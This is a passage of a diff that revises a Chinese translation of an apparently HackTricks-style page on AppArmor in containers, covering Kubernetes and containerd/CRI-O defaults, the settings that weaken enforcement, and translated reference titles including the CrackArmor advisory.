+| Kubernetes | 有条件的默认设置 | 如果未指定 `appArmorProfile.type`，默认值为 `RuntimeDefault`，但仅当节点上启用了 AppArmor 时才会应用 | `securityContext.appArmorProfile.type: Unconfined`、配置较弱的 `securityContext.appArmorProfile.type: Localhost`，以及不支持 AppArmor 的节点 |
+| Kubernetes 下的 containerd / CRI-O | 遵循节点/运行时的支持情况 | Kubernetes 支持的常见运行时支持 AppArmor，但实际强制执行仍取决于节点支持情况和工作负载设置 | 与 Kubernetes 行相同；直接配置运行时也可以完全跳过 AppArmor |
 
-对于 AppArmor，最重要的变量往往是**主机**，而不只是 runtime。在未启用 AppArmor 的节点上，manifest 中的 profile 设置并不会创建安全限制。
+对于 AppArmor，最重要的变量往往是**主机**，而不仅仅是运行时。在清单中设置配置文件，并不会在未启用 AppArmor 的节点上实现限制。
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>参考资料
 
-- [1] [Kubernetes security context：AppArmor profile 字段和节点支持行为](https://kubernetes.io/docs/tasks/configure-pod-container/security-context/)
-- [2] [Ubuntu 24.04 `apparmor.d(5)` manpage：exec transitions、`change_profile`、`userns` 和 profile flags](https://manpages.ubuntu.com/manpages/noble/en/man5/apparmor.d.5.html)
+- [1] [Kubernetes 安全上下文：AppArmor 配置文件字段和节点支持行为](https://kubernetes.io/docs/tasks/configure-pod-container/security-context/)
+- [2] [Ubuntu 24.04 `apparmor.d(5)` 手册页：执行转换、`change_profile`、`userns` 和配置文件标志](https://manpages.ubuntu.com/manpages/noble/en/man5/apparmor.d.5.html)
 - [3] [Qualys CrackArmor 技术公告](https://cdn2.qualys.com/advisory/2026/03/10/crack-armor.txt)
 - [4] [Ubuntu CrackArmor 漏洞知识库](https://ubuntu.com/security/vulnerabilities/crackarmor)
 {{#include ../../../../banners/hacktricks-training.md}}
